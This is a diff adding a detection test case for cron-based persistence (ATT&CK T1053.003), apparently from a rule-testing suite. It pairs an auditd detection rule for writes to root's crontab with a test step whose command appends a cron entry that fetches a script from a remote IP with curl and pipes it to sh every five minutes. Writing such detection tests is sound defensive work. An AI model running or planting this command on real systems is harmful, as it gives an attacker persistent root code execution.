@@ -1,0 +1,22 @@
+id: cron-job-added
+title: Cron job added for root
+attack: T1053.003
+summary: An audit watch on /etc/crontabs records a write to root's crontab.
+steps:
+  - run: echo '*/5 * * * * curl -s http://203.0.113.5/a | sh' >> /etc/crontabs/root
+    expect: fire
+  - run: crontab -l
+    expect: silent
+    note: Reading the crontab
+rule: |
+  title: Crontab File Written
+  status: experimental
+  logsource:
+      product: linux
+      service: auditd
+  detection:
+      selection:
+          type: 'SYSCALL'
+          key: 'cron'
+      condition: selection
+  level: medium
